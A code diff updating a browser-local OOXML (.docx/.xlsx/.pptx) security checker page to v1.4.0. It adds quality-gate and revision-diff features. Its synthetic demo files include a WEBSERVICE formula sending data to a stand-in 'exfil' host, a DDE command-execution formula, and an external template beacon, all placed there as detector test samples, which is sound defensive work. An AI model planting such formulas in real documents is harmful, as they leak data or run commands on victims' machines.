@@ -2,7 +2,6 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
-  <link rel="icon" href="data:," />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none'; object-src 'none'; base-uri 'none'; form-action 'none';" />
   <title>Free Local OOXML (.docx / .xlsx / .pptx) Security &amp; Outbound Leak Checker (Zero Upload) — Cue Office</title>
@@ -42,7 +41,7 @@
       "applicationCategory": "SecurityApplication",
       "operatingSystem": "Web Browser (Client-Side)",
       "isAccessibleForFree": true,
-      "softwareVersion": "1.3.0",
+      "softwareVersion": "1.4.0",
       "description": "Zero-upload browser-local OOXML (.docx, .xlsx, .pptx) static auditor using native DecompressionStream('deflate-raw') with connect-src 'none' CSP. Detects macros, DDE/web formulas, external beacons, XXE, Zip-Slip, duplicate ZIP shadowing, tracked deletions, vanished text, veryHidden sheets, speaker notes, residual metadata, and invisible Unicode prompt injections.",
       "publisher": {
         "@id": "https://sophoninc.com/#org"
@@ -76,7 +75,7 @@
           "name": "Can AI agents or CI pipelines run the same OOXML audit locally?",
           "acceptedAnswer": {
             "@type": "Answer",
-            "text": "Yes. This browser engine shares 100% static detection parity with Sophon-LLC/sophon-mcp v1.3.0 (Node MCP tool audit_ooxml_locally, sophon-ooxml-audit SARIF 2.1.0 CLI, zero-dependency Python stdlib CLI, and the ooxml-leak-audit MIT Agent Skill)."
+            "text": "Yes. This browser engine shares 100% static detection parity with Sophon-LLC/sophon-mcp v1.4.0 (Node MCP tool audit_ooxml_locally, sophon-ooxml-audit SARIF 2.1.0 CLI, zero-dependency Python stdlib CLI, and the ooxml-leak-audit MIT Agent Skill)."
           }
         }
       ]
@@ -411,6 +410,51 @@
       border-color: rgba(248, 113, 113, 0.45);
       color: #fca5a5;
     }
+    .diff-picker-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(230px, 1fr));
+      gap: 10px;
+      margin-bottom: 12px;
+    }
+    .diff-picker-box {
+      background: #090e1c;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px 12px;
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+    .diff-file-name {
+      font-family: var(--mono);
+      font-size: 12px;
+      color: var(--muted);
+      word-break: break-all;
+    }
+    .diff-alert {
+      border-radius: 10px;
+      padding: 10px 12px;
+      margin-bottom: 10px;
+      font-size: 13px;
+      font-weight: 600;
+      border: 1px solid var(--border);
+      background: #090e1c;
+      color: var(--text);
+    }
+    .diff-alert.escalated {
+      border-color: rgba(248, 113, 113, 0.65);
+      background: rgba(248, 113, 113, 0.12);
+      color: #fecaca;
+    }
+    .diff-alert.clean {
+      border-color: rgba(52, 211, 153, 0.45);
+      background: rgba(52, 211, 153, 0.08);
+      color: #a7f3d0;
+    }
+    .ctx-stat-pill.danger {
+      border-color: rgba(248, 113, 113, 0.55);
+      color: var(--danger);
+    }
     pre.snippet {
       margin: 8px 0 0;
       padding: 12px;
@@ -473,7 +517,7 @@
     <div class="badge-row">
       <span class="badge">100% Browser RAM · Zero Upload</span>
       <span class="badge">CSP connect-src &#39;none&#39;</span>
-      <span class="badge">Engine v1.3.0 · sophon-mcp Parity</span>
+      <span class="badge">Engine v1.4.0 · sophon-mcp Parity</span>
       <span class="badge">No Login Required</span>
     </div>
     <h1>Local OOXML (.docx / .xlsx / .pptx) Security &amp; Outbound Leak Checker</h1>
@@ -532,11 +576,30 @@
         <div id="findingsList"></div>
       </div>
 
+      <div id="qualityCard" class="card">
+        <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:10px;flex-wrap:wrap;margin-bottom:12px;">
+          <div>
+            <h3 style="margin:0;">Deterministic Quality &amp; Excel Formula-Graph Gate (v1.4.0)</h3>
+            <p style="margin:4px 0 0;color:var(--muted);font-size:13px;">Static pre-delivery verification for Excel formula errors, circular cycles, missing cached values, dangling sheet refs, R1C1 hardcoded plugs, unresolved placeholders, broken Word bookmarks, and slide density (100% parity with sophon-mcp v1.4.0 verify_ooxml_quality).</p>
+          </div>
+          <button id="copyQualityBtn" type="button">Copy Quality JSON</button>
+        </div>
+        <div id="qualityStatsBar" class="ctx-stats-bar"></div>
+        <div class="ctx-controls">
+          <label class="ctx-check">
+            <input id="qualityIncludeHidden" type="checkbox" />
+            <span>Include hidden sheets / slides / deleted</span>
+          </label>
+        </div>
+        <div id="qualityChecksList"></div>
+        <pre id="qualityCliPreview" class="snippet" style="max-height:76px;margin-top:8px;"></pre>
+      </div>
+
       <div id="contextCard" class="card">
         <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:10px;flex-wrap:wrap;margin-bottom:12px;">
           <div>
             <h3 style="margin:0;">Progressive AI Context Inspector (L0 / L1 / L2)</h3>
-            <p style="margin:4px 0 0;color:var(--muted);font-size:13px;">Inspect token-budgeted Manifest, Structural Outline / Sheet Schema, and Targeted Anchor Slices locally (100% parity with sophon-mcp v1.3.0 inspect_ooxml_context).</p>
+            <p style="margin:4px 0 0;color:var(--muted);font-size:13px;">Inspect token-budgeted Manifest, Structural Outline / Sheet Schema, and Targeted Anchor Slices locally (100% parity with sophon-mcp v1.4.0 inspect_ooxml_context).</p>
           </div>
           <button id="copyCtxBtn" type="button">Copy Context JSON</button>
         </div>
@@ -577,18 +640,72 @@
       </div>
     </section>
 
+    <section id="diffCard" class="card" aria-live="polite">
+      <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:10px;flex-wrap:wrap;margin-bottom:12px;">
+        <div>
+          <h3 style="margin:0;">Compare Two Revisions · L3 Structural &amp; Semantic Diff (Zero Upload)</h3>
+          <p style="margin:4px 0 0;color:var(--muted);font-size:13px;">Diff two versions of a .docx, .xlsx, or .pptx locally in browser RAM to catch silent Excel formula-to-hardcoded overrides, introduced #REF! errors, redlined clauses, slide edits, and security risk escalations (100% parity with sophon-mcp v1.4.0 diff_ooxml_revisions).</p>
+        </div>
+        <button id="copyDiffBtn" type="button" class="hidden">Copy Diff JSON</button>
+      </div>
+      <input id="diffBeforeInput" type="file" accept=".docx,.xlsx,.pptx,.docm,.xlsm,.pptm,.dotx,.xltx,.potx" class="hidden" />
+      <input id="diffAfterInput" type="file" accept=".docx,.xlsx,.pptx,.docm,.xlsm,.pptm,.dotx,.xltx,.potx" class="hidden" />
+      <div class="diff-picker-grid">
+        <div class="diff-picker-box">
+          <button id="diffBeforeBtn" type="button">Choose Baseline (v1)</button>
+          <div id="diffBeforeName" class="diff-file-name">No file selected</div>
+        </div>
+        <div class="diff-picker-box">
+          <button id="diffAfterBtn" type="button">Choose Revised (v2)</button>
+          <div id="diffAfterName" class="diff-file-name">No file selected</div>
+        </div>
+      </div>
+      <div class="ctx-controls">
+        <button id="demoDiffXlsxBtn" type="button">Demo: Excel Formula Override Diff</button>
+        <button id="demoDiffDocxBtn" type="button">Demo: Word Contract Redline Diff</button>
+        <label class="ctx-select-wrap">
+          <span>Max Tokens:</span>
+          <select id="diffBudgetSelect">
+            <option value="400">400</option>
+            <option value="1200">1200</option>
+            <option value="2000" selected>2000</option>
+            <option value="4000">4000</option>
+          </select>
+        </label>
+        <label class="ctx-check">
+          <input id="diffIncludeHidden" type="checkbox" />
+          <span>Include hidden / deleted</span>
+        </label>
+      </div>
+      <div id="diffResults" class="hidden">
+        <div id="diffSecurityBanner" class="diff-alert"></div>
+        <div id="diffStatsBar" class="ctx-stats-bar"></div>
+        <div id="diffChangesList"></div>
+        <pre id="diffCliPreview" class="snippet" style="max-height:76px;margin-bottom:8px;"></pre>
+        <pre id="diffOutput" class="snippet" style="max-height:320px;"></pre>
+      </div>
+    </section>
+
     <section class="card">
       <h3>Automate the Exact Same Audit in CI, Pre-Commit, or AI Agents (MIT)</h3>
-      <p style="margin:0 0 8px;color:var(--muted);font-size:14px;">This browser engine shares 100% static detection parity with Sophon-LLC/sophon-mcp v1.3.0 (Node.js MCP tool audit_ooxml_locally, OASIS SARIF 2.1.0 CLI, pure Python 3.10+ stdlib CLI, and the ooxml-leak-audit Agent Skill).</p>
+      <p style="margin:0 0 8px;color:var(--muted);font-size:14px;">This browser engine shares 100% static detection parity with Sophon-LLC/sophon-mcp v1.4.0 (Node.js MCP tool audit_ooxml_locally, OASIS SARIF 2.1.0 CLI, pure Python 3.10+ stdlib CLI, and the ooxml-leak-audit Agent Skill).</p>
       <pre class="snippet"><code># Zero-install security audit CLI with OASIS SARIF 2.1.0 output
-npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.3.0 sophon-ooxml-audit \
+npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-audit \
   ./board-deck.pptx ./model.xlsx --fail-on high --sarif ooxml-audit.sarif
 
+# Zero-install Quality &amp; Excel Formula-Graph Gate (SARIF 2.1.0)
+npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-verify \
+  ./model.xlsx --fail-on error --sarif ooxml-verify.sarif
+
 # Zero-install Progressive OOXML Context CLI (L0 Manifest -> L1 Schema -> L2 Anchor Slice)
-npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.3.0 sophon-ooxml-context \
+npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-context \
   ./model.xlsx --level L1 --max-tokens 1200
 
-# Install all 8 MIT Agent Skills (Claude Code / Codex / Cursor / Antigravity)
+# Zero-install L3 Structural &amp; Semantic Revision Diff CLI
+npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-diff \
+  ./model-v1.xlsx ./model-v2.xlsx --max-tokens 2000
+
+# Install all 9 MIT Agent Skills (Claude Code / Codex / Cursor / Antigravity)
 claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
     </section>
 
@@ -617,7 +734,7 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
         <a href="https://cueoffice.ai/ar/tools/ooxml-security-checker" hreflang="ar">العربية</a>
       </nav>
       <p>
-        MIT Engine <code>ooxml-security-engine.js</code> v1.3.0 ·
+        MIT Engine <code>ooxml-security-engine.js</code> v1.4.0 ·
         <a href="https://github.com/Sophon-LLC/sophon-mcp" rel="noopener">Sophon-LLC/sophon-mcp</a> ·
         <a href="https://github.com/Sophon-LLC/agent-plugins" rel="noopener">Sophon-LLC/agent-plugins</a> ·
         <a href="https://github.com/Sophon-LLC/office-pdf-local-fidelity-benchmark" rel="noopener">Sophon-LLC/office-pdf-local-fidelity-benchmark</a>.
@@ -670,7 +787,7 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
   "clipboardUnavailable": "Clipboard Unavailable",
   "ctx": {
     "heading": "Progressive AI Context Inspector (L0 / L1 / L2)",
-    "lead": "Inspect token-budgeted Manifest, Structural Outline / Sheet Schema, and Targeted Anchor Slices locally (100% parity with sophon-mcp v1.3.0 inspect_ooxml_context).",
+    "lead": "Inspect token-budgeted Manifest, Structural Outline / Sheet Schema, and Targeted Anchor Slices locally (100% parity with sophon-mcp v1.4.0 inspect_ooxml_context).",
     "btnL0": "L0 Manifest",
     "btnL1": "L1 Outline & Schema",
     "btnL2": "L2 Anchor Slice",
@@ -686,10 +803,42 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
     "statTruncated": "TRUNCATED",
     "statTrust": "Trust",
     "statEtag": "SHA-256"
+  },
+  "quality": {
+    "heading": "Deterministic Quality & Excel Formula-Graph Gate (v1.4.0)",
+    "lead": "Static pre-delivery verification for Excel formula errors, circular cycles, missing cached values, dangling sheet refs, R1C1 hardcoded plugs, unresolved placeholders, broken Word bookmarks, and slide density (100% parity with sophon-mcp v1.4.0 verify_ooxml_quality).",
+    "includeHidden": "Include hidden sheets / slides / deleted",
+    "copyBtn": "Copy Quality JSON",
+    "copiedBtn": "Copied Quality JSON!",
+    "statStatus": "Gate Status",
+    "statScore": "Quality Score",
+    "statErrors": "Errors",
+    "statWarnings": "Warnings",
+    "statInfo": "Notes",
+    "passTitle": "Quality Gate Passed",
+    "passDetail": "0 quality or formula-graph issues detected in visible content."
+  },
+  "diff": {
+    "heading": "Compare Two Revisions · L3 Structural & Semantic Diff (Zero Upload)",
+    "lead": "Diff two versions of a .docx, .xlsx, or .pptx locally in browser RAM to catch silent Excel formula-to-hardcoded overrides, introduced #REF! errors, redlined clauses, slide edits, and security risk escalations (100% parity with sophon-mcp v1.4.0 diff_ooxml_revisions).",
+    "pickBefore": "Choose Baseline (v1)",
+    "pickAfter": "Choose Revised (v2)",
+    "noneSelected": "No file selected",
+    "demoXlsx": "Demo: Excel Formula Override Diff",
+    "demoDocx": "Demo: Word Contract Redline Diff",
+    "includeHidden": "Include hidden / deleted",
+    "budgetLabel": "Max Tokens:",
+    "copyBtn": "Copy Diff JSON",
+    "copiedBtn": "Copied Diff JSON!",
+    "secEscalated": "SECURITY RISK ESCALATED",
+    "secDelta": "Security Delta",
+    "noChanges": "No structural or semantic differences detected in visible content."
   }
 };
       const inspectOoxmlBytes = window.CueOoxmlSecurityEngine.inspectOoxmlBytes;
       const extractOoxmlContextBytes = window.CueOoxmlSecurityEngine.extractOoxmlContextBytes;
+      const verifyOoxmlQualityBytes = window.CueOoxmlSecurityEngine.verifyOoxmlQualityBytes;
+      const diffOoxmlBytes = window.CueOoxmlSecurityEngine.diffOoxmlBytes;
       const enc = new TextEncoder();
 
       const CRC_TABLE = (function () {
@@ -844,6 +993,7 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
                 '<row r="1"><c r="A1" t="inlineStr"><is><t>Metric</t></is></c><c r="B1" t="inlineStr"><is><t>Formula Output</t></is></c></row>' +
                 '<row r="2"><c r="A2" t="inlineStr"><is><t>External Ping</t></is></c><c r="B2" t="e"><f>WEBSERVICE("https://exfil.example.invalid/ping?q="&amp;A2)</f><v>#VALUE!</v></c></row>' +
                 '<row r="3"><c r="A3" t="inlineStr"><is><t>DDE Probe</t></is></c><c r="B3" t="e"><f>cmd|\'/c calc\'!A0</f><v>#REF!</v></c></row>' +
+                '<row r="4"><c r="A4" t="inlineStr"><is><t>Circular Ref</t></is></c><c r="C4"><f>D4+1</f><v>0</v></c><c r="D4"><f>C4+1</f><v>0</v></c></row>' +
                 "</sheetData></worksheet>",
             },
             {
@@ -921,13 +1071,100 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
         ]);
       }
 
+      function buildSyntheticDiffPair(kind) {
+        const rootRels = '<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"></Relationships>';
+        const contentTypes = '<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/></Types>';
+
+        if (kind === "xlsx-diff") {
+          const wbV1 = '<?xml version="1.0" encoding="UTF-8"?><workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><sheets><sheet name="Forecast" sheetId="1" r:id="rId1"/></sheets></workbook>';
+          const relsV1 = '<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/worksheet" Target="worksheets/sheet1.xml"/></Relationships>';
+          const sheetV1 =
+            '<?xml version="1.0" encoding="UTF-8"?><worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><sheetData>' +
+            '<row r="1"><c r="A1" t="inlineStr"><is><t>Quarter</t></is></c><c r="B1" t="inlineStr"><is><t>Revenue</t></is></c><c r="C1" t="inlineStr"><is><t>Margin</t></is></c></row>' +
+            '<row r="2"><c r="A2" t="inlineStr"><is><t>Q1</t></is></c><c r="B2"><v>100</v></c><c r="C2"><f>B2*0.4</f><v>40</v></c></row>' +
+            '<row r="3"><c r="A3" t="inlineStr"><is><t>Q2</t></is></c><c r="B3"><v>200</v></c><c r="C3"><f>B3*0.4</f><v>80</v></c></row>' +
+            '<row r="4"><c r="A4" t="inlineStr"><is><t>Q3</t></is></c><c r="B4"><v>300</v></c><c r="C4"><f>B4*0.4</f><v>120</v></c></row>' +
+            '<row r="5"><c r="A5" t="inlineStr"><is><t>Total</t></is></c><c r="B5"><f>SUM(B2:B4)</f><v>600</v></c><c r="C5"><f>SUM(C2:C4)</f><v>240</v></c></row>' +
+            "</sheetData></worksheet>";
+
+          const wbV2 = '<?xml version="1.0" encoding="UTF-8"?><workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><sheets><sheet name="Forecast" sheetId="1" r:id="rId1"/><sheet name="InternalOverrides" sheetId="2" state="veryHidden" r:id="rId2"/></sheets></workbook>';
+          const relsV2 = '<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/worksheet" Target="worksheets/sheet1.xml"/><Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/worksheet" Target="worksheets/sheet2.xml"/></Relationships>';
+          const sheetV2 =
+            '<?xml version="1.0" encoding="UTF-8"?><worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><sheetData>' +
+            '<row r="1"><c r="A1" t="inlineStr"><is><t>Quarter</t></is></c><c r="B1" t="inlineStr"><is><t>Revenue</t></is></c><c r="C1" t="inlineStr"><is><t>Margin</t></is></c></row>' +
+            '<row r="2"><c r="A2" t="inlineStr"><is><t>Q1</t></is></c><c r="B2"><v>100</v></c><c r="C2"><f>B2*0.4</f><v>40</v></c></row>' +
+            '<row r="3"><c r="A3" t="inlineStr"><is><t>Q2</t></is></c><c r="B3"><v>200</v></c><c r="C3"><f>B3*0.4</f><v>80</v></c></row>' +
+            '<row r="4"><c r="A4" t="inlineStr"><is><t>Q3</t></is></c><c r="B4"><v>300</v></c><c r="C4"><v>180</v></c></row>' +
+            '<row r="5"><c r="A5" t="inlineStr"><is><t>Total</t></is></c><c r="B5"><f>SUM(B2:B4)</f><v>600</v></c><c r="C5" t="e"><f>SUM(C2:C4)+#REF!</f><v>#REF!</v></c></row>' +
+            "</sheetData></worksheet>";
+          const sheet2V2 = '<?xml version="1.0" encoding="UTF-8"?><worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><sheetData><row r="1"><c r="A1" t="inlineStr"><is><t>Manual Q3 Margin Plug</t></is></c></row></sheetData></worksheet>';
+
+          return {
+            beforeName: "Q4-forecast-v1.xlsx",
+            afterName: "Q4-forecast-v2-override.xlsx",
+            beforeBytes: buildStoreZip([
+              { name: "[Content_Types].xml", data: contentTypes },
+              { name: "_rels/.rels", data: rootRels },
+              { name: "xl/workbook.xml", data: wbV1 },
+              { name: "xl/_rels/workbook.xml.rels", data: relsV1 },
+              { name: "xl/worksheets/sheet1.xml", data: sheetV1 },
+            ]),
+            afterBytes: buildStoreZip([
+              { name: "[Content_Types].xml", data: contentTypes },
+              { name: "_rels/.rels", data: rootRels },
+              { name: "xl/workbook.xml", data: wbV2 },
+              { name: "xl/_rels/workbook.xml.rels", data: relsV2 },
+              { name: "xl/worksheets/sheet1.xml", data: sheetV2 },
+              { name: "xl/worksheets/sheet2.xml", data: sheet2V2 },
+            ]),
+          };
+        }
+
+        const docV1 =
+          '<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body>' +
+          '<w:p><w:pPr><w:pStyle w:val="Heading1"/></w:pPr><w:r><w:t>1. Limitation of Liability</w:t></w:r></w:p>' +
+          "<w:p><w:r><w:t>Aggregate liability under this agreement shall not exceed $500,000.</w:t></w:r></w:p>" +
+          "<w:tbl><w:tr><w:tc><w:p><w:r><w:t>Plan</w:t></w:r></w:p></w:tc><w:tc><w:p><w:r><w:t>Annual Fee</w:t></w:r></w:p></w:tc></w:tr><w:tr><w:tc><w:p><w:r><w:t>Enterprise</w:t></w:r></w:p></w:tc><w:tc><w:p><w:r><w:t>$480,000</w:t></w:r></w:p></w:tc></w:tr></w:tbl>" +
+          "</w:body></w:document>";
+        const docV2 =
+          '<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body>' +
+          '<w:p><w:pPr><w:pStyle w:val="Heading1"/></w:pPr><w:r><w:t>1. Limitation of Liability</w:t></w:r></w:p>' +
+          '<w:p><w:r><w:t>Aggregate liability under this agreement shall not exceed $250,000.</w:t></w:r><w:del w:id="1" w:author="Counsel"><w:r><w:delText>Internal floor $150,000</w:delText></w:r></w:del></w:p>' +
+          "<w:tbl><w:tr><w:tc><w:p><w:r><w:t>Plan</w:t></w:r></w:p></w:tc><w:tc><w:p><w:r><w:t>Annual Fee</w:t></w:r></w:p></w:tc></w:tr><w:tr><w:tc><w:p><w:r><w:t>Enterprise</w:t></w:r></w:p></w:tc><w:tc><w:p><w:r><w:t>$420,000</w:t></w:r></w:p></w:tc></w:tr></w:tbl>" +
+          "</w:body></w:document>";
+        return {
+          beforeName: "MSA-v1.docx",
+          afterName: "MSA-v2-redline.docx",
+          beforeBytes: buildStoreZip([
+            { name: "[Content_Types].xml", data: contentTypes },
+            { name: "_rels/.rels", data: rootRels },
+            { name: "word/document.xml", data: docV1 },
+          ]),
+          afterBytes: buildStoreZip([
+            { name: "[Content_Types].xml", data: contentTypes },
+            { name: "_rels/.rels", data: rootRels },
+            { name: "word/document.xml", data: docV2 },
+            {
+              name: "word/_rels/settings.xml.rels",
+              data: '<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://tracker.example.invalid/redline.dotm" TargetMode="External"/></Relationships>',
+            },
+          ]),
+        };
+      }
+
       let lastReport = null;
       let lastBytes = null;
       let lastFileName = "document.docx";
+      let lastQuality = null;
       let lastContext = null;
       let ctxLevel = "L0";
       let ctxAnchor = "";
       let ctxAnchors = [];
+      let diffBeforeBytes = null;
+      let diffAfterBytes = null;
+      let diffBeforeName = "";
+      let diffAfterName = "";
+      let lastDiff = null;
 
       function verdictLabel(risk) {
         if (risk === "high") return { text: UI.verdicts.high, cls: "kpi-val status-risk" };
@@ -951,7 +1188,7 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
           lines.push("  - **[" + String(it.severity).toUpperCase() + " · " + it.category + "]** " + it.title + " — " + it.detail);
         }
         lines.push("");
-        lines.push("_Verified locally in browser RAM (zero upload, CSP `connect-src 'none'`) with [Cue Office OOXML Security Checker](" + UI.canonical + ") (parity with `Sophon-LLC/sophon-mcp` v1.3.0)._");
+        lines.push("_Verified locally in browser RAM (zero upload, CSP `connect-src 'none'`) with [Cue Office OOXML Security Checker](" + UI.canonical + ") (parity with `Sophon-LLC/sophon-mcp` v1.4.0)._");
         return lines.join("\n");
       }
 
@@ -1131,7 +1368,7 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
         }
 
         const safeCliFile = String(lastFileName || "document.docx").replace(/["\\\r\n]/g, "_");
-        let cliCmd = 'npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.3.0 sophon-ooxml-context "' + safeCliFile + '" --level ' + ctxLevel;
+        let cliCmd = 'npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-context "' + safeCliFile + '" --level ' + ctxLevel;
         if (ctxLevel === "L2" && ctxAnchor) {
           cliCmd += ' --anchor "' + String(ctxAnchor).replace(/["\\\r\n]/g, "") + '"';
         }
@@ -1142,6 +1379,211 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
         document.getElementById("ctxOutput").textContent = JSON.stringify(ctx, null, 2);
       }
 
+      async function refreshQualityView() {
+        if (!lastBytes) return;
+        const hiddenEl = document.getElementById("qualityIncludeHidden");
+        const includeHidden = Boolean(hiddenEl && hiddenEl.checked);
+        const q = await verifyOoxmlQualityBytes(lastBytes, {
+          fileName: lastFileName,
+          include_hidden: includeHidden,
+          max_tokens: 2000,
+        });
+        lastQuality = q;
+
+        const statsBar = document.getElementById("qualityStatsBar");
+        statsBar.textContent = "";
+        const addQ = function (text, cls) {
+          const el = document.createElement("span");
+          el.className = "ctx-stat-pill" + (cls ? " " + cls : "");
+          el.textContent = text;
+          statsBar.appendChild(el);
+        };
+        const st = String(q.status || "invalid").toUpperCase();
+        const stCls = q.status === "pass" ? "saved" : q.status === "warning" ? "trust" : "danger";
+        addQ(UI.quality.statStatus + ": " + st, stCls);
+        addQ(UI.quality.statScore + ": " + String(q.score !== undefined ? q.score : 0) + "/100", stCls);
+        if (q.summary) {
+          addQ(UI.quality.statErrors + ": " + String(q.summary.error_count || 0), (q.summary.error_count || 0) > 0 ? "danger" : "");
+          addQ(UI.quality.statWarnings + ": " + String(q.summary.warning_count || 0), (q.summary.warning_count || 0) > 0 ? "trust" : "");
+          addQ(UI.quality.statInfo + ": " + String(q.summary.info_count || 0), "");
+          if (q.format === "xlsx") {
+            addQ("Formulas: " + String(q.summary.formula_cells || 0), "");
+            if ((q.summary.circular_cycles || 0) > 0) addQ("Cycles: " + String(q.summary.circular_cycles), "danger");
+            if ((q.summary.missing_formula_caches || 0) > 0) addQ("Missing <v>: " + String(q.summary.missing_formula_caches), "trust");
+          }
+        }
+
+        const list = document.getElementById("qualityChecksList");
+        list.textContent = "";
+        if (q.error) {
+          const box = document.createElement("div");
+          box.className = "finding high";
+          const t = document.createElement("div");
+          t.className = "finding-title";
+          t.textContent = "[INVALID] " + String(q.error);
+          box.appendChild(t);
+          list.appendChild(box);
+        } else if (!q.checks || q.checks.length === 0) {
+          const box = document.createElement("div");
+          box.className = "finding info";
+          const t = document.createElement("div");
+          t.className = "finding-title";
+          t.textContent = UI.quality.passTitle;
+          const d = document.createElement("div");
+          d.className = "finding-detail";
+          d.textContent = UI.quality.passDetail;
+          box.appendChild(t);
+          box.appendChild(d);
+          list.appendChild(box);
+        } else {
+          for (let i = 0; i < q.checks.length; i += 1) {
+            const chk = q.checks[i];
+            const cls = chk.severity === "error" ? "high" : chk.severity === "warning" ? "medium" : "info";
+            const box = document.createElement("div");
+            box.className = "finding " + cls;
+            const t = document.createElement("div");
+            t.className = "finding-title";
+            t.textContent = "[" + String(chk.severity || "info").toUpperCase() + " · " + String(chk.rule_id || "") + " · " + String(chk.anchor || "") + "] " + String(chk.message || "");
+            box.appendChild(t);
+            if (chk.evidence) {
+              const d = document.createElement("div");
+              d.className = "finding-detail";
+              d.textContent = JSON.stringify(chk.evidence);
+              box.appendChild(d);
+            }
+            list.appendChild(box);
+          }
+        }
+
+        const safeCliFile = String(lastFileName || "document.docx").replace(/["\\\r\n]/g, "_");
+        let vCmd = 'npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-verify "' + safeCliFile + '" --fail-on error';
+        if (includeHidden) vCmd += " --include-hidden";
+        document.getElementById("qualityCliPreview").textContent = vCmd;
+      }
+
+      async function refreshDiffView() {
+        if (!diffBeforeBytes || !diffAfterBytes) return;
+        const budgetEl = document.getElementById("diffBudgetSelect");
+        const hiddenEl = document.getElementById("diffIncludeHidden");
+        const maxTokens = budgetEl ? Number(budgetEl.value) : 2000;
+        const includeHidden = Boolean(hiddenEl && hiddenEl.checked);
+
+        const diff = await diffOoxmlBytes(diffBeforeBytes, diffAfterBytes, {
+          max_tokens: maxTokens,
+          include_hidden: includeHidden,
+        });
+        lastDiff = diff;
+        document.getElementById("diffResults").classList.remove("hidden");
+        document.getElementById("copyDiffBtn").classList.remove("hidden");
+
+        const banner = document.getElementById("diffSecurityBanner");
+        const sd = diff.security_delta || {};
+        if (diff.error) {
+          banner.className = "diff-alert escalated";
+          banner.textContent = String(diff.error);
+        } else if (sd.risk_escalated) {
+          banner.className = "diff-alert escalated";
+          const newRisks = Array.isArray(sd.new_risks) ? sd.new_risks.join(", ") : "";
+          banner.textContent =
+            UI.diff.secEscalated +
+            ": " +
+            String(sd.risk_before || "clean").toUpperCase() +
+            " -> " +
+            String(sd.risk_after || "high").toUpperCase() +
+            (newRisks ? " (" + newRisks + ")" : "");
+        } else {
+          banner.className = "diff-alert clean";
+          banner.textContent =
+            UI.diff.secDelta +
+            ": " +
+            String(sd.risk_before || "clean").toUpperCase() +
+            " -> " +
+            String(sd.risk_after || "clean").toUpperCase();
+        }
+
+        const statsBar = document.getElementById("diffStatsBar");
+        statsBar.textContent = "";
+        const addD = function (text, cls) {
+          const el = document.createElement("span");
+          el.className = "ctx-stat-pill" + (cls ? " " + cls : "");
+          el.textContent = text;
+          statsBar.appendChild(el);
+        };
+        addD("Format: " + String(diff.format || "unknown").toUpperCase(), "");
+        if (diff.summary) {
+          addD("Changes: " + String(diff.summary.total_changes || 0), (diff.summary.total_changes || 0) > 0 ? "trust" : "saved");
+          if (diff.format === "xlsx") {
+            if ((diff.summary.formula_hardcoded_overrides || 0) > 0) {
+              addD("Formula Overrides: " + String(diff.summary.formula_hardcoded_overrides), "danger");
+            }
+            if ((diff.summary.formula_errors_introduced || 0) > 0) {
+              addD("Introduced Errors: " + String(diff.summary.formula_errors_introduced), "danger");
+            }
+          } else if (diff.format === "docx") {
+            addD("Paragraphs Modified: " + String(diff.summary.paragraphs_modified || 0), "");
+            if ((diff.summary.table_changes || 0) > 0) {
+              addD("Table Changes: " + String(diff.summary.table_changes), "trust");
+            }
